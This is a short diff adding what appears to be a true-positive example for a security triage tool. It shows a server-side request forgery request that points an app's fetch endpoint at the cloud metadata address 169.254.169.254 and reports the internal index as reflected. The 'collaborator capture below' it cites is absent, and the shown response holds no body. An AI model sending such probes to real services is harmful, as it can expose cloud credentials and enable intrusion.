@@ -1,0 +1,8 @@
+$ GET /fetch?url=http://169.254.169.254/latest/meta-data/
+
+HTTP/1.1 200 OK
+
+(request accepted; see the collaborator capture below)
+
+--- TP SHAPE ---
+the response reflected the INTERNAL metadata index body (an attacker-chosen internal target the app should not reach), proving a server-side fetch in-band.
